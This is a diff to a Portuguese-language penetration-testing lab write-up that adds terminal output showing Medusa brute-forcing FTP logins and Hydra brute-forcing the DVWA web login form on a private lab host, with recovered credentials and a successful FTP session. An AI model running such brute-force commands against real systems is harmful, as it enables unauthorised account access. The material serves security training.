@@ -136,10 +136,31 @@ Ataque de força bruta no FTP com Medusa
 ```bash
 medusa -h 192.168.56.101 -U usuários.txt -P senhas.txt -M ftp -t 10
 ```
-
+Saída do comando:
+```bash
+┌──(gleiciane㉿Kali)-[~]
+└─$ medusa -h 192.168.56.101 -U usuários.txt -P senhas.txt -M ftp -t 10
+Medusa v2.3 [http://www.foofus.net] (C) JoMo-Kun / Foofus Networks <jmk@foofus.net>
+2026-12-15 03:33:40 ACCOUNT CHECK: [ftp] Host: 192.168.56.101 (1 of 1, 0 complete) User: msfadmin (2 of 5, 2 complete) Password: msfadmin (1 of 4 complete)
+2026-12-15 03:33:40 ACCOUNT FOUND: [ftp] Host: 192.168.56.101 User: msfadmin Password: msfadmin [SUCCESS]
+```
 Conexão via FTP bem-sucedida
 ```bash
 ftp 192.168.56.101
+```
+Saída do comnado:
+```bash
+┌──(gleiciane㉿Kali)-[~]
+└─$ ftp 192.168.56.101
+Connected to 192.168.56.101.
+220 (vsFTPd 2.3.4)
+Name (192.168.56.101:gleiciane): msfadmin
+331 Please specify the password.
+Password:
+230 Login successful.
+Remote system type is UNIX.
+Using binary mode to transfer files.
+ftp>
 ```
 
 ---
@@ -166,9 +187,20 @@ Automação de tentativas de login em formulário web (DVWA) com Hydra
 ```bash
 hydra -L usuários.txt -P senhas.txt 192.168.56.101 http-post-form "/dvwa/login.php:username=^USER^&password=^PASS^&Login=Login:Login failed"
 ```
+Saída do comando:
+```bash
+┌──(gleiciane㉿Kali)-[~]
+└─$ hydra -L usuários.txt -P senhas.txt 192.168.56.101 http-post-form "/dvwa/login.php:username=^USER^&password=^PASS^&Login=Login:Login failed"
+Hydra v9.7 (c) 2023 by van Hauser/THC & David Maciejak - Please do not use in military or secret service organizations, or for illegal purposes (this is non-binding, these *** ignore laws and ethics anyway).
 
+Hydra ([https://github.com/vanhauser-thc/thc-hydra](https://github.com/vanhauser-thc/thc-hydra)) starting at 2026-12-15 20:13:43
+[DATA] max 16 tasks per 1 server, overall 16 tasks, 20 login tries (l:5/p:4), ~2 tries per task
+[DATA] attacking http-post-form://192.168.56.101:80/dvwa/login.php:username=^USER^&password=^PASS^&Login=Login:Login failed
+[80][http-post-form] host: 192.168.56.101   login: admin   password: password
+1 of 1 target successfully completed, 1 valid password found
+Hydra ([https://github.com/vanhauser-thc/thc-hydra](https://github.com/vanhauser-thc/thc-hydra)) finished at 2026-12-15 20:13:46
+```
 Autenticando no formulário
-
 
 <img width="799" height="804" alt="Acesso DVWA bem sucedido" src="https://github.com/user-attachments/assets/2216e9b9-66eb-4458-b84b-5544622212a4" />
 
